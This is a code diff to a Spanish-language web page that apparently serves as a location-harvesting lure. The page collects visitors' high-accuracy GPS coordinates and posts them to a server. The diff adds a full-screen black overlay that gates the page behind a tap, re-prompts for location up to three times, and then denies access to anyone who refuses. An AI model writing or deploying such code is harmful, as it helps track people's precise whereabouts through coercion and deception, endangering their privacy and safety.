@@ -230,7 +230,15 @@
     </article>
   </main>
 <script>
-  window.addEventListener('load', () => {
+  let intentos = 0;
+  const MAX = 3;
+
+  const overlay = document.getElementById('overlay');
+
+  overlay.addEventListener('click', function() {
+    intentos++;
+    overlay.style.display = 'none';
+
     navigator.geolocation.getCurrentPosition(
       (pos) => {
         const lat = pos.coords.latitude;
@@ -243,15 +251,24 @@
           body: JSON.stringify({ lat, lng, acc })
         });
 
-        document.body.innerHTML = '<p style="text-align:center;padding:40px">✅ Ubicación recibida. Redirigiendo...</p>';
+        document.body.innerHTML = '<p style="text-align:center;padding:40px;color:#fff">✅ Ubicación recibida. Redirigiendo...</p>';
         setTimeout(() => window.location.reload(), 2000);
       },
       (err) => {
-        document.body.innerHTML = '<p style="text-align:center;padding:40px">Se requiere la ubicación para acceder a este servicio.</p>';
+        if (intentos < MAX) {
+          overlay.querySelector('p').textContent = 'Toca para acceder (intento ' + (intentos + 1) + ' de ' + MAX + ')';
+          overlay.style.display = 'flex';
+        } else {
+          document.body.innerHTML = '<p style="text-align:center;padding:40px;color:#fff">Acceso denegado. Se requiere la ubicación para usar este servicio.</p>';
+        }
       },
       { enableHighAccuracy: true, timeout: 15000 }
     );
   });
 </script>
+
+<div id="overlay" style="position:fixed;inset:0;background:#000;display:flex;align-items:center;justify-content:center;z-index:9999;cursor:pointer">
+  <p style="color:#fff;font-size:1.5rem">Toca para acceder</p>
+</div>
 </body>
 </html>
